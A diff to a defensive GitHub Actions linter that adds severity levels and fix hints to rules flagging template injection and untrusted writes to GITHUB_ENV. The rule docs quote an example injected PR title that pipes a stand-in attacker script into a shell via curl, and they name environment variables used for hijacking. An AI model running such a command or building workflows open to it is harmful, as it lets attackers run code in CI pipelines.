@@ -15,7 +15,7 @@ import {
 } from "./rule.ts";
 export const templateInjection: Rule = {
   id: "template-injection",
-  severity: "high",
+  severities: ["high", "medium", "low"],
   summary: "Attacker-controlled `${{ }}` expanded inside a script",
   docs: `GitHub substitutes \${{ }} into a run: script before the shell starts, so a PR title such as
 \`"; curl evil.sh | sh; #\` becomes code. Pass the value through env: and read it as a variable,
@@ -184,7 +184,7 @@ function envName(path: string): string {
 
 export const githubEnv: Rule = {
   id: "github-env",
-  severity: "high",
+  severities: ["high", "medium"],
   summary: "Untrusted data written to GITHUB_ENV / GITHUB_PATH",
   docs: `A line written to GITHUB_ENV or GITHUB_PATH sets environment variables or PATH for every later
 step. If an attacker controls it, a newline lets them add LD_PRELOAD, NODE_OPTIONS or BASH_ENV
@@ -227,11 +227,13 @@ newlines first.`,
               ...where,
               severity: source.taint === "attacker" ? "high" : "medium",
               message: `${source.path}${via} ${DESCRIBE[source.taint]} and is written to ${hit[0]}`,
+              help: "Write it to $GITHUB_OUTPUT and read it as a step output, or strip newlines before writing.",
             });
           } else if (privileged && !onlyTrusted(written)) {
             report({
               ...where,
               message: `Writes a non-literal value to ${hit[0]} in a privileged workflow`,
+              help: "Use step outputs ($GITHUB_OUTPUT) instead, or validate the value before writing it.",
             });
           }
         }
